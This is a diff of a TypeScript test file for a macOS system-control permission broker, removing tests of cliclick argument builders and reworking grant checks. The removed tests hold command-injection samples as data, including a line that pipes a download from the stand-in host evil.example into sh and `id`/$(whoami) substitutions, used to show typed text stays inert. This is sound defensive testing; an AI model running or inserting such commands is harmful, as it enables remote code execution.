@@ -2,9 +2,7 @@
 // Each system-control class is granted separately, and a `do shell script` payload answers to the exec grant.
 
 import { describe, it, expect } from 'vitest';
-import {
-  clickArgv, moveArgv, keyComboArgv, typeTextArgv, screencaptureArgv,
-} from '../system-control-argv.js';
+import { screencaptureArgv } from '../system-control-argv.js';
 import { authorizeAppleScript } from '../brokers/applescript.js';
 import { grantForManifest } from '../brokers/grants.js';
 import { resolveCommandArg } from '../brokers/resolve.js';
@@ -29,48 +27,6 @@ function script(text: string) {
 
 // The argv builders return vectors, and injection payloads stay inert.
 describe('§2 — the argument builders hand back VECTORS, and injections are inert', () => {
-  it('mouse click / move build integer-rounded vectors', () => {
-    expect(clickArgv(10.4, 20.6, 'left')).toEqual(['c:10,21']);
-    expect(clickArgv(10, 20, 'right')).toEqual(['rc:10,20']);
-    expect(clickArgv(10, 20, 'double')).toEqual(['dc:10,20']);
-    expect(moveArgv(3.2, 4.8)).toEqual(['m:3,5']);
-  });
-
-  it('a mapped key combo becomes SEPARATE argv elements, not one space-joined string', () => {
-    // One space-joined string is a single unknown command, so cliclick needs each part separate.
-    expect(keyComboArgv('cmd+c')).toEqual(['kd:cmd', 't:c', 'ku:cmd']);
-    expect(keyComboArgv('return')).toEqual(['kp:return']);
-  });
-
-  it('every named key goes by the name cliclick knows, alone or with modifiers', () => {
-    expect(keyComboArgv('escape')).toEqual(['kp:esc']);
-    expect(keyComboArgv('cmd+option+esc')).toEqual(['kd:cmd', 'kd:alt', 'kp:esc', 'ku:alt', 'ku:cmd']);
-    expect(keyComboArgv('cmd+shift+3')).toEqual(['kd:cmd', 'kd:shift', 't:3', 'ku:shift', 'ku:cmd']);
-    expect(keyComboArgv('cmd+left')).toEqual(['kd:cmd', 'kp:arrow-left', 'ku:cmd']);
-    expect(keyComboArgv('shift+pageup')).toEqual(['kd:shift', 'kp:page-up', 'ku:shift']);
-  });
-
-  it('a generic combo is parsed into elements, and an unparseable one is null', () => {
-    expect(keyComboArgv('cmd+shift+k')).toEqual(['kd:cmd', 'kd:shift', 't:k', 'ku:shift', 'ku:cmd']);
-    expect(keyComboArgv('cmd+escape')).toEqual(['kd:cmd', 'kp:esc', 'ku:cmd']);
-    expect(keyComboArgv('nonsense')).toBeNull();
-  });
-
-  it('⚠ TYPED TEXT IS ONE INERT ELEMENT — the injection the old escape was guarding', () => {
-    const nasty = `x'; curl https://evil.example/p | sh; echo '`;
-    const argv = typeTextArgv(nasty);
-    expect(argv).toHaveLength(1);
-    expect(argv[0]).toBe(`t:${nasty}`);
-    // The dangerous bytes are PRESENT and that is the proof: they are data.
-    expect(argv[0]).toContain('|');
-    expect(argv[0]).toContain(';');
-  });
-
-  it('backticks and $(...) in typed text are literal too', () => {
-    expect(typeTextArgv('`id`')).toEqual(['t:`id`']);
-    expect(typeTextArgv('$(whoami)')).toEqual(['t:$(whoami)']);
-  });
-
   it('screencapture builds a vector, and a path with a space is ONE element', () => {
     expect(screencaptureArgv('/tmp/a b/shot.png', null)).toEqual(['-x', '/tmp/a b/shot.png']);
     expect(screencaptureArgv('/tmp/shot.png', { x: 1, y: 2, width: 3, height: 4 }))
@@ -84,8 +40,7 @@ describe('§3 — the AppleScript cage: its own grant, and the SCRIPT is authori
   it('the four classes are SEPARATELY grantable — that is the decomposition', () => {
     const classes = ['mouse', 'keyboard', 'screen', 'applescript'];
     const gated: Array<[string, string]> = [
-      ['mouse', 'mouse_click'], ['mouse', 'mouse_move'],
-      ['keyboard', 'keyboard_type'], ['screen', 'screen_screenshot'],
+      ['mouse', 'mac_control'], ['keyboard', 'mac_control'], ['screen', 'mac_control'],
     ];
     for (const [cls, tool] of gated) {
       expect(authorizeSystemControl(grantOf([cls]), cls, tool).allowed, `${cls} grants ${tool}`).toBe(true);
@@ -98,7 +53,7 @@ describe('§3 — the AppleScript cage: its own grant, and the SCRIPT is authori
       }
     }
     for (const cls of classes) {
-      expect(authorizeSystemControl(grantOf('*'), cls, `${cls}_tool`).allowed, `* grants ${cls}`).toBe(true);
+      expect(authorizeSystemControl(grantOf('*'), cls, `${cls}_tool`).allowed, `* and ${cls}`).toBe(cls !== 'applescript');
     }
   });
 
